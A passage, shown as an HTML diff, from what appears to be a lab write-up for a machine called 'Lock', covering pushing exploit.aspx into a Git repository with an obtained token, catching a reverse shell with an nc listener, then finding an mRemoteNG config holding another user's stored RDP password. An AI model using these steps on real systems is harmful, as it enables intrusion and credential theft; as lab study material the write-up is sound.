+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>git add exploit.aspx</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>git commit -m &quot;meow&quot;</span>
+[main d182b50] meow
+ 1 file changed, 45 insertions(+)
+ create mode 100644 exploit.aspx</pre></div></figure>
 <p>Next, we configure our Git to use the authorization token we obtained earlier:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>git config --local http.extraHeader &quot;Authorization: token &lt;REDACTED&gt;&quot;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>git config --local http.extraHeader &quot;Authorization: token &lt;REDACTED&gt;&quot;</span></pre></div></figure>
 <p>Finally, we push the commit to the remote repository</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>git push origin main</span><br><span class="line is-out">Enumerating objects: 4, done.</span><br><span class="line is-out">Counting objects: 100% (4/4), done.</span><br><span class="line is-out">Delta compression using up to 4 threads</span><br><span class="line is-out">Compressing objects: 100% (3/3), done.</span><br><span class="line is-out">Writing objects: 100% (3/3), 1.41 KiB | 1.42 MiB/s, done.</span><br><span class="line is-out">Total 3 (delta 1), reused 0 (delta 0), pack-reused 0</span><br><span class="line is-out">remote: . Processing 1 references</span><br><span class="line is-out">remote: Processed 1 references in total</span><br><span class="line is-out">To &lt;http://lock.vl:3000/ellen.freeman/website&gt;</span><br><span class="line is-out">   73cdcc1..d182b50  main -&gt; main</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>git push origin main</span>
+Enumerating objects: 4, done.
+Counting objects: 100% (4/4), done.
+Delta compression using up to 4 threads
+Compressing objects: 100% (3/3), done.
+Writing objects: 100% (3/3), 1.41 KiB | 1.42 MiB/s, done.
+Total 3 (delta 1), reused 0 (delta 0), pack-reused 0
+remote: . Processing 1 references
+remote: Processed 1 references in total
+To &lt;http://lock.vl:3000/ellen.freeman/website&gt;
+   73cdcc1..d182b50  main -&gt; main</pre></div></figure>
 <p>Now, let’s setup a listener and then request our shell like this</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>rlwrap nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br></pre></td></tr></table></div></figure>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>curl &lt;http://lock.vl/exploit.aspx&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>rlwrap nc -nlvp 443</span>
+listening on [any] 443 ...</pre></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>curl &lt;http://lock.vl/exploit.aspx&gt;</span></pre></div></figure>
 <p>We got a shell as the <code>lock\\ellen.freeman</code> user :)</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>rlwrap nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br><span class="line is-out">connect to [10.8.0.210] from (UNKNOWN) [10.10.78.126] 50949</span><br><span class="line is-out">Microsoft Windows [Version 10.0.20348.2159]</span><br><span class="line is-out">(c) Microsoft Corporation. All rights reserved.</span><br><span class="line is-out"></span><br><span class="line is-out">c:\\windows\\system32\\inetsrv&gt;whoami</span><br><span class="line is-out">whoami</span><br><span class="line is-out">lock\\ellen.freeman</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>rlwrap nc -nlvp 443</span>
+listening on [any] 443 ...
+connect to [10.8.0.210] from (UNKNOWN) [10.10.78.126] 50949
+Microsoft Windows [Version 10.0.20348.2159]
+(c) Microsoft Corporation. All rights reserved.
+
+c:\\windows\\system32\\inetsrv&gt;whoami
+whoami
+lock\\ellen.freeman</pre></div></figure>
 <h2 id="ellen-freeman-to-gale-dekarios"><a href="#ellen-freeman-to-gale-dekarios" class="headerlink" title="ellen.freeman to gale.dekarios"></a>ellen.freeman to gale.dekarios</h2><p>As you can see, we have another user called <code class="nb">gale.dekarios</code> that we need to escalate to</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\\Users&gt; </span>ls</span><br><span class="line is-out">ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\\Users</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">d-----        12/27/2023   2:00 PM                .NET v4.5</span><br><span class="line is-out">d-----        12/27/2023   2:00 PM                .NET v4.5 Classic</span><br><span class="line is-out">d-----        12/27/2023  12:01 PM                Administrator</span><br><span class="line is-out">d-----        12/28/2023  11:36 AM                ellen.freeman</span><br><span class="line is-out">d-----        12/28/2023   6:14 AM                gale.dekarios</span><br><span class="line is-out">d-r---        12/27/2023  10:21 AM                Public</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\\Users&gt; </span>ls</span>
+ls
+
+    Directory: C:\\Users
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----        12/27/2023   2:00 PM                .NET v4.5
+d-----        12/27/2023   2:00 PM                .NET v4.5 Classic
+d-----        12/27/2023  12:01 PM                Administrator
+d-----        12/28/2023  11:36 AM                ellen.freeman
+d-----        12/28/2023   6:14 AM                gale.dekarios
+d-r---        12/27/2023  10:21 AM                Public</pre></div></figure>
 <p>Inside ellen.freeman’s Documents directory, there’s an interesting config file</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>cd C:\\users\\ellen.freeman\\documents</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\\users\\ellen.freeman\\documents&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\\users\\ellen.freeman\\documents</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----        12/28/2023   5:59 AM           3341 config.xml</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>cd C:\\users\\ellen.freeman\\documents</span>
+<span class="is-cmd"><span class="m-prompt">PS C:\\users\\ellen.freeman\\documents&gt; </span>ls</span>
+
+    Directory: C:\\users\\ellen.freeman\\documents
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----        12/28/2023   5:59 AM           3341 config.xml</pre></div></figure>
 <p><strong>config.xml</strong></p>
-<figure class="highlight xml"><div class="code-bar"><span class="code-lang">XML</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?xml version=<span class="string">&quot;1.0&quot;</span> encoding=<span class="string">&quot;utf-8&quot;</span>?&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">mrng:Connections</span> <span class="attr">xmlns:mrng</span>=<span class="string">&quot;&lt;http://mremoteng.org&gt;&quot;</span> <span class="attr">Name</span>=<span class="string">&quot;Connections&quot;</span> <span class="attr">Export</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EncryptionEngine</span>=<span class="string">&quot;AES&quot;</span> <span class="attr">BlockCipherMode</span>=<span class="string">&quot;GCM&quot;</span> <span class="attr">KdfIterations</span>=<span class="string">&quot;1000&quot;</span> <span class="attr">FullFileEncryption</span>=<span class="string">&quot;false&quot;</span> <span class="attr">Protected</span>=<span class="string">&quot;sDkrKn0JrG4oAL4GW8BctmMNAJfcdu/ahPSQn3W5DPC3vPRiNwfo7OH11trVPbhwpy+1FnqfcPQZ3olLRy+DhDFp&quot;</span> <span class="attr">ConfVersion</span>=<span class="string">&quot;2.6&quot;</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">Node</span> <span class="attr">Name</span>=<span class="string">&quot;RDP/Gale&quot;</span> <span class="attr">Type</span>=<span class="string">&quot;Connection&quot;</span> <span class="attr">Descr</span>=<span class="string">&quot;&quot;</span> <span class="attr">Icon</span>=<span class="string">&quot;mRemoteNG&quot;</span> <span class="attr">Panel</span>=<span class="string">&quot;General&quot;</span> <span class="attr">Id</span>=<span class="string">&quot;a179606a-a854-48a6-9baa-491d8eb3bddc&quot;</span> <span class="attr">Username</span>=<span class="string">&quot;Gale.Dekarios&quot;</span> <span class="attr">Domain</span>=<span class="string">&quot;&quot;</span> <span class="attr">Password</span>=<span class="string">&quot;&lt;REDACTED&gt;&quot;</span> <span class="attr">Hostname</span>=<span class="string">&quot;Lock&quot;</span> <span class="attr">Protocol</span>=<span class="string">&quot;RDP&quot;</span> <span class="attr">PuttySession</span>=<span class="string">&quot;Default Settings&quot;</span> <span class="attr">Port</span>=<span class="string">&quot;3389&quot;</span> <span class="attr">ConnectToConsole</span>=<span class="string">&quot;false&quot;</span> <span class="attr">UseCredSsp</span>=<span class="string">&quot;true&quot;</span> <span class="attr">RenderingEngine</span>=<span class="string">&quot;IE&quot;</span> <span class="attr">ICAEncryptionStrength</span>=<span class="string">&quot;EncrBasic&quot;</span> <span class="attr">RDPAuthenticationLevel</span>=<span class="string">&quot;NoAuth&quot;</span> <span class="attr">RDPMinutesToIdleTimeout</span>=<span class="string">&quot;0&quot;</span> <span class="attr">RDPAlertIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">LoadBalanceInfo</span>=<span class="string">&quot;&quot;</span> <span class="attr">Colors</span>=<span class="string">&quot;Colors16Bit&quot;</span> <span class="attr">Resolution</span>=<span class="string">&quot;FitToWindow&quot;</span> <span class="attr">AutomaticResize</span>=<span class="string">&quot;true&quot;</span> <span class="attr">DisplayWallpaper</span>=<span class="string">&quot;false&quot;</span> <span class="attr">DisplayThemes</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EnableFontSmoothing</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EnableDesktopComposition</span>=<span class="string">&quot;false&quot;</span> <span class="attr">CacheBitmaps</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectDiskDrives</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectPorts</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectPrinters</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectSmartCards</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectSound</span>=<span class="string">&quot;DoNotPlay&quot;</span> <span class="attr">SoundQuality</span>=<span class="string">&quot;Dynamic&quot;</span> <span class="attr">RedirectKeys</span>=<span class="string">&quot;false&quot;</span> <span class="attr">Connected</span>=<span class="string">&quot;false&quot;</span> <span class="attr">PreExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">PostExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">MacAddress</span>=<span class="string">&quot;&quot;</span> <span class="attr">UserField</span>=<span class="string">&quot;&quot;</span> <span class="attr">ExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCCompression</span>=<span class="string">&quot;CompNone&quot;</span> <span class="attr">VNCEncoding</span>=<span class="string">&quot;EncHextile&quot;</span> <span class="attr">VNCAuthMode</span>=<span class="string">&quot;AuthVNC&quot;</span> <span class="attr">VNCProxyType</span>=<span class="string">&quot;ProxyNone&quot;</span> <span class="attr">VNCProxyIP</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCProxyPort</span>=<span class="string">&quot;0&quot;</span> <span class="attr">VNCProxyUsername</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCProxyPassword</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCColors</span>=<span class="string">&quot;ColNormal&quot;</span> <span class="attr">VNCSmartSizeMode</span>=<span class="string">&quot;SmartSAspect&quot;</span> <span class="attr">VNCViewOnly</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RDGatewayUsageMethod</span>=<span class="string">&quot;Never&quot;</span> <span class="attr">RDGatewayHostname</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayUseConnectionCredentials</span>=<span class="string">&quot;Yes&quot;</span> <span class="attr">RDGatewayUsername</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayPassword</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayDomain</span>=<span class="string">&quot;&quot;</span> <span class="attr">InheritCacheBitmaps</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritColors</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDescription</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDisplayThemes</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDisplayWallpaper</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritEnableFontSmoothing</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritEnableDesktopComposition</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDomain</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritIcon</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPanel</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPort</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritProtocol</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPuttySession</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectDiskDrives</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectKeys</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectPorts</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectPrinters</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectSmartCards</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectSound</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritSoundQuality</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritResolution</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritAutomaticResize</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUseConsoleSession</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUseCredSsp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRenderingEngine</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritICAEncryptionStrength</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPAuthenticationLevel</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPMinutesToIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPAlertIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritLoadBalanceInfo</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPreExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPostExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritMacAddress</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUserField</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCCompression</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCEncoding</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCAuthMode</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyType</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyIP</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyPort</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCColors</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCSmartSizeMode</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCViewOnly</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUsageMethod</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayHostname</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUseConnectionCredentials</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayDomain</span>=<span class="string">&quot;false&quot;</span> /&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">mrng:Connections</span>&gt;</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight xml"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?xml version=<span class="string">&quot;1.0&quot;</span> encoding=<span class="string">&quot;utf-8&quot;</span>?&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">mrng:Connections</span> <span class="attr">xmlns:mrng</span>=<span class="string">&quot;&lt;http://mremoteng.org&gt;&quot;</span> <span class="attr">Name</span>=<span class="string">&quot;Connections&quot;</span> <span class="attr">Export</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EncryptionEngine</span>=<span class="string">&quot;AES&quot;</span> <span class="attr">BlockCipherMode</span>=<span class="string">&quot;GCM&quot;</span> <span class="attr">KdfIterations</span>=<span class="string">&quot;1000&quot;</span> <span class="attr">FullFileEncryption</span>=<span class="string">&quot;false&quot;</span> <span class="attr">Protected</span>=<span class="string">&quot;sDkrKn0JrG4oAL4GW8BctmMNAJfcdu/ahPSQn3W5DPC3vPRiNwfo7OH11trVPbhwpy+1FnqfcPQZ3olLRy+DhDFp&quot;</span> <span class="attr">ConfVersion</span>=<span class="string">&quot;2.6&quot;</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">Node</span> <span class="attr">Name</span>=<span class="string">&quot;RDP/Gale&quot;</span> <span class="attr">Type</span>=<span class="string">&quot;Connection&quot;</span> <span class="attr">Descr</span>=<span class="string">&quot;&quot;</span> <span class="attr">Icon</span>=<span class="string">&quot;mRemoteNG&quot;</span> <span class="attr">Panel</span>=<span class="string">&quot;General&quot;</span> <span class="attr">Id</span>=<span class="string">&quot;a179606a-a854-48a6-9baa-491d8eb3bddc&quot;</span> <span class="attr">Username</span>=<span class="string">&quot;Gale.Dekarios&quot;</span> <span class="attr">Domain</span>=<span class="string">&quot;&quot;</span> <span class="attr">Password</span>=<span class="string">&quot;&lt;REDACTED&gt;&quot;</span> <span class="attr">Hostname</span>=<span class="string">&quot;Lock&quot;</span> <span class="attr">Protocol</span>=<span class="string">&quot;RDP&quot;</span> <span class="attr">PuttySession</span>=<span class="string">&quot;Default Settings&quot;</span> <span class="attr">Port</span>=<span class="string">&quot;3389&quot;</span> <span class="attr">ConnectToConsole</span>=<span class="string">&quot;false&quot;</span> <span class="attr">UseCredSsp</span>=<span class="string">&quot;true&quot;</span> <span class="attr">RenderingEngine</span>=<span class="string">&quot;IE&quot;</span> <span class="attr">ICAEncryptionStrength</span>=<span class="string">&quot;EncrBasic&quot;</span> <span class="attr">RDPAuthenticationLevel</span>=<span class="string">&quot;NoAuth&quot;</span> <span class="attr">RDPMinutesToIdleTimeout</span>=<span class="string">&quot;0&quot;</span> <span class="attr">RDPAlertIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">LoadBalanceInfo</span>=<span class="string">&quot;&quot;</span> <span class="attr">Colors</span>=<span class="string">&quot;Colors16Bit&quot;</span> <span class="attr">Resolution</span>=<span class="string">&quot;FitToWindow&quot;</span> <span class="attr">AutomaticResize</span>=<span class="string">&quot;true&quot;</span> <span class="attr">DisplayWallpaper</span>=<span class="string">&quot;false&quot;</span> <span class="attr">DisplayThemes</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EnableFontSmoothing</span>=<span class="string">&quot;false&quot;</span> <span class="attr">EnableDesktopComposition</span>=<span class="string">&quot;false&quot;</span> <span class="attr">CacheBitmaps</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectDiskDrives</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectPorts</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectPrinters</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectSmartCards</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RedirectSound</span>=<span class="string">&quot;DoNotPlay&quot;</span> <span class="attr">SoundQuality</span>=<span class="string">&quot;Dynamic&quot;</span> <span class="attr">RedirectKeys</span>=<span class="string">&quot;false&quot;</span> <span class="attr">Connected</span>=<span class="string">&quot;false&quot;</span> <span class="attr">PreExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">PostExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">MacAddress</span>=<span class="string">&quot;&quot;</span> <span class="attr">UserField</span>=<span class="string">&quot;&quot;</span> <span class="attr">ExtApp</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCCompression</span>=<span class="string">&quot;CompNone&quot;</span> <span class="attr">VNCEncoding</span>=<span class="string">&quot;EncHextile&quot;</span> <span class="attr">VNCAuthMode</span>=<span class="string">&quot;AuthVNC&quot;</span> <span class="attr">VNCProxyType</span>=<span class="string">&quot;ProxyNone&quot;</span> <span class="attr">VNCProxyIP</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCProxyPort</span>=<span 